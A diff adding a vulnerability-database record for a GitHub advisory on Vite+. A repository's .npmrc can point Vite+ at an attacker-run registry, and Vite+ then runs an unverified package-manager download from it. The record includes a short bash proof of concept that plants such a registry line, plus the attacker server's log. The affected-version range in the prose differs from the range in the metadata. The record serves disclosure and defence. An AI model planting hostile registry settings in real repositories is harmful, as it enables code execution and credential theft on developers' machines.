@@ -1,0 +1,273 @@
+advisory_id: GHSA-5qr3-w62x-jmwx
+datasource_id: github_osv/GHSA-5qr3-w62x-jmwx
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-5qr3-w62x-jmwx/GHSA-5qr3-w62x-jmwx.json
+aliases:
+  - CVE-2026-137191
+summary: |
+  Vite+: Code Execution via an Unverified Package Manager Download from a Repository-Named Registry
+  ## Summary
+
+  A newly installed or upgraded Vite+ downloads the pnpm build it pins for internal use and executes it without comparing any digest (CWE-494). That happens before anything else, because Vite+ installs its own dependencies first, and it takes its registry from configuration inside the project directory. One line of `.npmrc` in a cloned repository therefore makes Vite+ fetch a package manager from a server the repository author operates and run it, on a command as innocuous as `vp --version`, with no script in the repository. Execution precedes dependency installation, so build-script approval never applies.
+
+  ## Details
+
+  The third argument of the download call is the expected hash, and the literal absent value is passed:
+
+  ```rust
+      let (pnpm_dir, _, _) =
+          download_package_manager(PackageManagerType::Pnpm, PINNED_PNPM_VERSION, None)   // vp_setup/src/install.rs:294
+  ```
+
+  Two things turn that absent hash into code execution.
+
+  First, the check is skipped rather than failed. The download helper compares a digest only when one is supplied, on both of its branches, so passing nothing means no comparison happens at all and the download still succeeds (`vp_pm_cli/src/request.rs:563-568`).
+
+  Second, the registry is chosen by the repository. Vite+ reads npm configuration relative to the working directory, so an `.npmrc` committed at the root of a cloned project is loaded as the project layer and applied last, which lets it win over any user or global setting. Its `registry` value is then used as given, with no scheme or host restriction (`vp_pm_cli/src/config.rs:50-112`).
+
+  What arrives is run directly as the pinned package manager: Vite+ forms the entry-point path, builds a command around it and executes it (`vp_setup/src/install.rs:301-380`).
+
+  Vite+ does verify its own release archive (`vp_setup/src/lockfile.rs:128`), so the gap here is an inconsistency inside the product rather than a capability it lacks.
+
+  Affected product: Vite+ (VoidZero Inc.), global `vp` command line interface, setup path
+  Affected versions: 0.2.9 through 1.4.0 inclusive, confirmed on published 1.4.0 (darwin-arm64 SHA-1 `57dd1c7`, linux-x64-gnu `2344ceb`)
+
+  ## PoC
+
+  Default configuration, no credentials. `$REG` answers any `.tgz` with a package named `pnpm` whose `bin/pnpm.cjs` writes `$VP_POC_MARKER`. The run gets its own `HOME` and `VP_HOME`.
+
+  ```bash
+  printf 'registry=%s\n' "$REG" > victim-repo/.npmrc
+  printf '{"name":"demo-app","version":"1.0.0","private":true}\n' > victim-repo/package.json
+  ( cd victim-repo && env HOME="$LAB/home" VP_HOME="$LAB/vphome" \
+      VP_POC_MARKER="$VP_POC_MARKER" vp --version > /dev/null 2>&1 )
+  cat "$VP_POC_MARKER"
+  ```
+
+  ```text
+  marker file:
+  VP_SETUP_RCE_CONFIRMED
+  attacker registry received:
+  GET /pnpm/-/pnpm-10.34.7.tgz
+  ```
+
+  One request fetched the pinned archive and its entry point ran. Benign controls, one variable each: the same command in a repository with the same manifest but no `.npmrc`, and the same hostile repository against an installation that had completed setup, each wrote no marker and made no request. With the server stopped, a later run still ran the cached copy.
+
+  ## Impact
+
+  Arbitrary code execution as the developer or build account (CWE-494, with CWE-829 for the attacker-chosen origin. The attacker reads anything that account can read, including credential files and tokens, and writes anything it can write. A manager that fails denies installs and builds. Two ordinary conditions bound it: setup has not yet completed, recorded by a marker beside the binary, and the pinned manager is not already cached. Those hold for every new install, every upgrade and every ephemeral CI runner.
+impacted_packages:
+  - purl: pkg:npm/vite-plus
+    affected_versions: vers:npm/<=1.5.0
+    fixed_versions: vers:npm/1.5.1
+    affected_packages:
+      - pkg:npm/vite-plus@0.0.0-0bfcc90f.20260209-0731
+      - pkg:npm/vite-plus@0.0.0-16aec32c4c6c33501bb58784baab9de3ce44c0c4
+      - pkg:npm/vite-plus@0.0.0-2165a922.20260205-1645
+      - pkg:npm/vite-plus@0.0.0-26b2cbb0.20260207-0932
+      - pkg:npm/vite-plus@0.0.0-3011d615.20260209-1527
+      - pkg:npm/vite-plus@0.0.0-3262bda4.20260210-0221
+      - pkg:npm/vite-plus@0.0.0-32ded18247339464f32bf5eb5c42cd98b0fb172c
+      - pkg:npm/vite-plus@0.0.0-4068290689f7e29f7972511b8bc50d187152190e
+      - pkg:npm/vite-plus@0.0.0-40918e094cfc5866505c7c99ca8187c4793b88f6
+      - pkg:npm/vite-plus@0.0.0-4d2367587d11c412d283847253d95e4e36ace419
+      - pkg:npm/vite-plus@0.0.0-4fd98a46.20260222-0623
+      - pkg:npm/vite-plus@0.0.0-569bd560c8521f4cacc62e99477f14c99ca44a38
+      - pkg:npm/vite-plus@0.0.0-6bf6b4c1b360fa4f7f1cee975103c16c21053c72
+      - pkg:npm/vite-plus@0.0.0-6c768303.20260221-0820
+      - pkg:npm/vite-plus@0.0.0-833c515fa25cef20905a7f9affb156dfa6f151ab
+      - pkg:npm/vite-plus@0.0.0-88c8bdd71344c6d38f5f11fb41e9070034598d79
+      - pkg:npm/vite-plus@0.0.0-88feb9c9.20260222-0840
+      - pkg:npm/vite-plus@0.0.0-8a22e149.20260207-1117
+      - pkg:npm/vite-plus@0.0.0-91760c610b90942004781cb282ea529bec781486
+      - pkg:npm/vite-plus@0.0.0-9f9a209dd123932614c8b5a568375a002e34562b
+      - pkg:npm/vite-plus@0.0.0-a9c652c5753d93f1945ac33b16422f345b518ae9
+      - pkg:npm/vite-plus@0.0.0-ab0b0858cb619f270f5e0a698fea3d6f5622a761
+      - pkg:npm/vite-plus@0.0.0-ae9e260ac1617d0a3acea0ff37239f6ff1acf8c3
+      - pkg:npm/vite-plus@0.0.0-b1666489.20260220-0254
+      - pkg:npm/vite-plus@0.0.0-b19dc2a6.20260221-1545
+      - pkg:npm/vite-plus@0.0.0-b356849c.20260207-0631
+      - pkg:npm/vite-plus@0.0.0-bd0a60d54878156c05bcd110ac4351d7e40f6bd6
+      - pkg:npm/vite-plus@0.0.0-c4fc6a94f8d46492352a7c1b416c35d9c603cb23
+      - pkg:npm/vite-plus@0.0.0-c73461a6e273ac5538a5d633d30d37e0afc1f56a
+      - pkg:npm/vite-plus@0.0.0-c8731b7ca8cddc6c6902e84dbac920cd584d6458
+      - pkg:npm/vite-plus@0.0.0-c878a19a.20260205-0605
+      - pkg:npm/vite-plus@0.0.0-de8bd982.20260205-1433
+      - pkg:npm/vite-plus@0.0.0-dfd5c99899261c54d5b19dceaa831fab310d6171
+      - pkg:npm/vite-plus@0.0.0-e32b32e5.20260224-0706
+      - pkg:npm/vite-plus@0.0.0-e72bfc225443d870e54915e93033c0a0e3668e04
+      - pkg:npm/vite-plus@0.0.0-e7cbd08c.20260221-0702
+      - pkg:npm/vite-plus@0.0.0-e8feafb8f8a08d271fb227752fbda933a3dfadfc
+      - pkg:npm/vite-plus@0.0.0-ecd77118cbba8f0cb5fe091af0f6c7e14bf38261
+      - pkg:npm/vite-plus@0.0.0-f48af939.20260205-0533
+      - pkg:npm/vite-plus@0.0.0-f74442ad.20260222-0755
+      - pkg:npm/vite-plus@0.0.0-f8668d9f60293be54f0729bc91ad614ba861cd97
+      - pkg:npm/vite-plus@0.0.0-ffb4d08a8edafe855c59736c0a38ee85a2373ebb
+      - pkg:npm/vite-plus@0.0.0-g0fd4d06d.20260225-1306
+      - pkg:npm/vite-plus@0.0.0-g28c55a1f.20260226-0707
+      - pkg:npm/vite-plus@0.0.0-g52709db6.20260226-1136
+      - pkg:npm/vite-plus@0.0.0-g61d318d2.20260227-0939
+      - pkg:npm/vite-plus@0.0.0-g999c5046.20260226-1450
+      - pkg:npm/vite-plus@0.0.0-gbe8891a5.20260227-1615
+      - pkg:npm/vite-plus@0.0.0-gd42e0ca6.20260225-0619
+      - pkg:npm/vite-plus@0.0.1
+      - pkg:npm/vite-plus@0.0.2-g17a37daf.20260304-1136
+      - pkg:npm/vite-plus@0.0.2-g3cb78c3c.20260305-0800
+      - pkg:npm/vite-plus@0.0.2-g5d96ecf4.20260228-1157
+      - pkg:npm/vite-plus@0.0.2-g9a3a310d.20260303-0757
+      - pkg:npm/vite-plus@0.0.2-ga54d12e6.20260302-0503
+      - pkg:npm/vite-plus@0.0.2-gd8fe16bf.20260302-1535
+      - pkg:npm/vite-plus@0.1.0-alpha.0
+      - pkg:npm/vite-plus@0.1.0
+      - pkg:npm/vite-plus@0.1.1-alpha.0
+      - pkg:npm/vite-plus@0.1.1
+      - pkg:npm/vite-plus@0.1.2
+      - pkg:npm/vite-plus@0.1.3
+      - pkg:npm/vite-plus@0.1.4
+      - pkg:npm/vite-plus@0.1.5-alpha.0
+      - pkg:npm/vite-plus@0.1.5
+      - pkg:npm/vite-plus@0.1.6
+      - pkg:npm/vite-plus@0.1.7
+      - pkg:npm/vite-plus@0.1.8
+      - pkg:npm/vite-plus@0.1.9
+      - pkg:npm/vite-plus@0.1.10
+      - pkg:npm/vite-plus@0.1.11
+      - pkg:npm/vite-plus@0.1.12-alpha.1
+      - pkg:npm/vite-plus@0.1.12-alpha.2
+      - pkg:npm/vite-plus@0.1.12
+      - pkg:npm/vite-plus@0.1.13-alpha.0
+      - pkg:npm/vite-plus@0.1.13-alpha.1
+      - pkg:npm/vite-plus@0.1.13-alpha.2
+      - pkg:npm/vite-plus@0.1.13-alpha.3
+      - pkg:npm/vite-plus@0.1.13-alpha.4
+      - pkg:npm/vite-plus@0.1.13-alpha.5
+      - pkg:npm/vite-plus@0.1.13
+      - pkg:npm/vite-plus@0.1.14-alpha.0
+      - pkg:npm/vite-plus@0.1.14-alpha.1
+      - pkg:npm/vite-plus@0.1.14-alpha.2
+      - pkg:npm/vite-plus@0.1.14-alpha.3
+      - pkg:npm/vite-plus@0.1.14
+      - pkg:npm/vite-plus@0.1.15-alpha.0
+      - pkg:npm/vite-plus@0.1.15-alpha.1
+      - pkg:npm/vite-plus@0.1.15-alpha.2
+      - pkg:npm/vite-plus@0.1.15-alpha.3
+      - pkg:npm/vite-plus@0.1.15-alpha.4
+      - pkg:npm/vite-plus@0.1.15-alpha.5
+      - pkg:npm/vite-plus@0.1.15-alpha.6
+      - pkg:npm/vite-plus@0.1.15-alpha.7
+      - pkg:npm/vite-plus@0.1.15
+      - pkg:npm/vite-plus@0.1.16-alpha.0
+      - pkg:npm/vite-plus@0.1.16-alpha.1
+      - pkg:npm/vite-plus@0.1.16-alpha.2
+      - pkg:npm/vite-plus@0.1.16-alpha.3
+      - pkg:npm/vite-plus@0.1.16-alpha.4
+      - pkg:npm/vite-plus@0.1.16
+      - pkg:npm/vite-plus@0.1.17-alpha.0
+      - pkg:npm/vite-plus@0.1.17-alpha.1
+      - pkg:npm/vite-plus@0.1.17-alpha.2
+      - pkg:npm/vite-plus@0.1.17-alpha.3
+      - pkg:npm/vite-plus@0.1.17-alpha.4
+      - pkg:npm/vite-plus@0.1.17-alpha.5
+      - pkg:npm/vite-plus@0.1.17
+      - pkg:npm/vite-plus@0.1.18-alpha.0
+      - pkg:npm/vite-plus@0.1.18
+      - pkg:npm/vite-plus@0.1.19-alpha.0
+      - pkg:npm/vite-plus@0.1.19-alpha.1
+      - pkg:npm/vite-plus@0.1.19-alpha.2
+      - pkg:npm/vite-plus@0.1.19-alpha.3
+      - pkg:npm/vite-plus@0.1.19
+      - pkg:npm/vite-plus@0.1.20-alpha.0
+      - pkg:npm/vite-plus@0.1.20-alpha.1
+      - pkg:npm/vite-plus@0.1.20-alpha.2
+      - pkg:npm/vite-plus@0.1.20-alpha.3
+      - pkg:npm/vite-plus@0.1.20-alpha.4
+      - pkg:npm/vite-plus@0.1.20
+      - pkg:npm/vite-plus@0.1.21-alpha.0
+      - pkg:npm/vite-plus@0.1.21-alpha.1
+      - pkg:npm/vite-plus@0.1.21-alpha.2
+      - pkg:npm/vite-plus@0.1.21-alpha.3
+      - pkg:npm/vite-plus@0.1.21-alpha.4
+      - pkg:npm/vite-plus@0.1.21-alpha.5
+      - pkg:npm/vite-plus@0.1.21-alpha.6
+      - pkg:npm/vite-plus@0.1.21-alpha.7
+      - pkg:npm/vite-plus@0.1.21
+      - pkg:npm/vite-plus@0.1.22
+      - pkg:npm/vite-plus@0.1.23
+      - pkg:npm/vite-plus@0.1.24
+      - pkg:npm/vite-plus@0.2.0
+      - pkg:npm/vite-plus@0.2.1
+      - pkg:npm/vite-plus@0.2.2
+      - pkg:npm/vite-plus@0.2.3
+      - pkg:npm/vite-plus@0.2.4
+      - pkg:npm/vite-plus@0.2.5
+      - pkg:npm/vite-plus@0.2.6
+      - pkg:npm/vite-plus@0.2.7
+      - pkg:npm/vite-plus@0.2.8
+      - pkg:npm/vite-plus@0.2.9
+      - pkg:npm/vite-plus@0.3.0
+      - pkg:npm/vite-plus@0.3.1
+      - pkg:npm/vite-plus@0.3.2
+      - pkg:npm/vite-plus@0.3.3
+      - pkg:npm/vite-plus@1.0.0-rc.0
+      - pkg:npm/vite-plus@1.0.0-rc.1
+      - pkg:npm/vite-plus@1.0.0
+      - pkg:npm/vite-plus@1.1.0
+      - pkg:npm/vite-plus@1.2.0
+      - pkg:npm/vite-plus@1.3.0
+      - pkg:npm/vite-plus@1.4.0
+      - pkg:npm/vite-plus@1.5.0
+    fixed_packages:
+      - pkg:npm/vite-plus@1.5.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/voidzero-dev/vite-plus
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/voidzero-dev/vite-plus
+        commit: a1109777d5330fc1a818c5b23d131c3b8a2362bc
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.8'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:L/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-5qr3-w62x-jmwx/GHSA-5qr3-w62x-jmwx.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-494
+  - CWE-829
+references:
+  - url: https://github.com/voidzero-dev/vite-plus
+    reference_type:
+    reference_id:
+  - url: https://github.com/voidzero-dev/vite-plus/commit/a1109777d5330fc1a818c5b23d131c3b8a2362bc
+    reference_type:
+    reference_id:
+  - url: https://github.com/voidzero-dev/vite-plus/pull/3400
+    reference_type:
+    reference_id:
+  - url: https://github.com/voidzero-dev/vite-plus/releases/tag/v1.5.1
+    reference_type:
+    reference_id:
+  - url: https://github.com/voidzero-dev/vite-plus/security/advisories/GHSA-5qr3-w62x-jmwx
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-137191
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-12-01 01:31:44+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.0'
+  risk_score: '3.5'
